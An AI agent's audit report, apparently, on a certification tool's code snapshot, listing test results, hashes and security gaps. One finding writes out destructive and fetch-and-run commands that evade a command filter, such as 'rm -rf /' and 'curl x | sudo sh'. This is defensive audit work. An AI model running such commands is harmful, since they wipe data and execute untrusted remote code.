@@ -1,0 +1,62 @@
+CLAUDE_SNAP=/home/shahid/.cache/aletheia-snaps/audit104r2-claude-QicP4e
+Permission allow rule (--allowed-tools): Bash(PYTHONPATH=* python3 *) has a * in a variable's value. A * also matches spaces, so this rule can also approve a different command that has python3 later in the line, without a prompt. Give the variable an exact value instead.
+**Verdict: FAIL**
+
+The tests, the 3-mode parity check and the float rejection all hold up. The verdict is FAIL for three reasons: the required `audit-check` command exits 1 on this snapshot, the report claims coverage the code doesn't have, and I found real bypasses. I edited no files.
+
+## Commands
+| Step | Result |
+|---|---|
+| `python3 -I -O -B -W error test_siliconcordat_d5_r5.py` | **exit 0**, 10 tests ran, OK |
+| `audit.py --standalone --json` under `-I -B`, `-I -O -B` and `-I -B -W error` | **exit 0** in all three. Output is byte-identical, sha256 `7ad6c996a355154f4b0d80fb21cc50f4c8eea2dc073f7f20f9a29da2f41f4487`. `payload_sha256` is `f1c33328…d402` and `certificate_sha256` is `c49eecbe…9252` |
+| `aletheia audit-check … --strict-ancestors --safety-scan --scripts …` | **exit 1, status=FAIL**: 1 of 2 scripts passed R4. The test script passed. `siliconcordat_d5_audit.py` exited 1 in all three modes with `CordatAuditError: intake-root-missing` |
+
+The `audit-check` failure happens because it runs `audit.py` with no arguments. That defaults to `--live` with `../intake-siliconcordat-d5`, which doesn't exist next to the snapshot. Refusing to fall back to standalone is correct behaviour. But report §4 says "`audit-check` PASS … `2/2` scripts bit-identical", and that can't be reproduced from this snapshot.
+
+## Hashes
+All four match the report's inventory table:
+- oracle: `4f0169fa2d059a18e25784438d5fcb71278c038185f26bfa15f23ff8b60eedc6`
+- audit: `605fa724f6b156ce61979c002037dfb9b50f913f01f1045feed69319de73705a`
+- test: `189f84d0500ff71340035afacfe0b9f1a466e47626dcf5e0e6929e227d9a511e`
+- certificate: `9718f9c7208b439b7e2d96c4234ce921c9a46495ec3e5f08c34351297e50d59f`
+
+The certificate file passes its own checks. Its self-hash `78e6bbcc…` and its payload hash `f1c33328…` both recompute. Its invariants equal a fresh oracle run, and the gate recomputes to the same result.
+
+## Bugs and overclaims found
+1. **Visibility bypass the report claims is covered.** `from vendor.splices.bounded_ratchet_gate import core` in `aletheia/cli.py` comes out `compliant=True`. Report §3.3 explicitly claims `from ... import` coverage; the test only exercises `…core import gate`. Three more forms also pass: `importlib.import_module('vendor.splices.<cap>.core')`, a quoted path `"vendor/splices/<cap>/core/gate.py"`, and `vendor.splices.<cap>.core,os`.
+2. **Unsafe-command filter evasions.** The report says the filter rejects "destructive recursive/forced deletions" and "pipe-to-shell". All of these are accepted:
+   - deletions: `` `rm -rf /` ``, `"rm" -rf /`, `\rm -rf /`, `rm -r *`, `rm -r .`, `find / -delete`, `git clean -fdx`
+   - pipe/eval to shell: `curl x | sudo sh`, `bash <(curl x)`, `sh -c "$(curl x)"`, `eval $(curl x)`
+   - auto-confirm fetches: `npm exec --yes`, `pnpm dlx`
+   - interpreter one-liners: `python3 -c "…shutil.rmtree('/')"`
+3. **Forged `audit_gate` with ints accepted.** If `invariant_*_ok` and `portal_conservation_ok` are set to `1` instead of `True`, `assemble_certificate` accepts it, because `1 == True` in dict equality and only `certified` is type-checked. The result is a different `payload_sha256` (`a160f545…` instead of `f1c33328…`). This contradicts the report's "exact-bool checking inside `assemble_certificate`".
+4. **The certifier only checks internal consistency; it doesn't recompute anything.** Each of these forgeries still certifies `True`:
+   - a false `BUDGET_EXCEEDED` label on a step that was within budget (4+2 ≤ 10), letting it go uncharged
+   - a committed step whose behaviour drops below the earlier best (the monotone rule isn't checked)
+   - `final_drift_sq` and `final_committed_weights` not cross-checked against the trace
+   - arbitrary rejection, veto and violation codes, e.g. `["a","b","c","d","e"]`
+   - an infeasible candidate selected after being renamed away from `cand-rogue-outlier`
+   - a Reply 9.1 multiplier forged as `-1/1`
+   - an empty defect dict with total 0
+5. **Airlock denylist is exact-name only.** Case-insensitive matching works (`ZONE_A_TRANSCRIPT` is caught). `zone-a-transcript`, `zoneATranscript` and `zone_a_transcript_raw` pass.
+6. **Minor parsing gaps:**
+   - Severance targets `host://.` and `host://a/./b` are accepted.
+   - URIs `https://-bad-.com`, `https://1.2.3.4` and port `00443` are accepted.
+   - A 5000-digit fraction raises `ValueError` instead of `CordatAuditError`.
+   - Missing keys raise `KeyError`.
+
+   These still fail closed, but with inconsistent error types.
+
+## What held up
+- **`_parse_frac_str`:** rejects double or plus signs, a zero denominator (`1/0`, `1/00`), surrounding spaces or a trailing newline, and Unicode digits.
+- **Float rejection:** catches float and complex values nested in sets, frozensets, tuples and dict keys.
+- **Bool/int handling:** bools are refused as counts.
+- **Zone-A tags:** tampering with them is caught.
+- **Mode flag:** a mismatch between execution mode and the live flag is refused.
+- **Reply 9.1 arithmetic** (−98001/2000) and the calibration-gap figures (44, 8, −19/5, 11/2) match the code.
+- **Decoy-masked clone control:** the case the report describes exists in the tests.
+- **Novelty claim:** tier N0, which matches what the code does.
+
+## Not verified
+- The R5 mutation-kill numbers (181/181 and 145/145): I didn't run `aletheia mutate`.
+- The `--live` run and the portal recount: the intake files are absent from the snapshot.
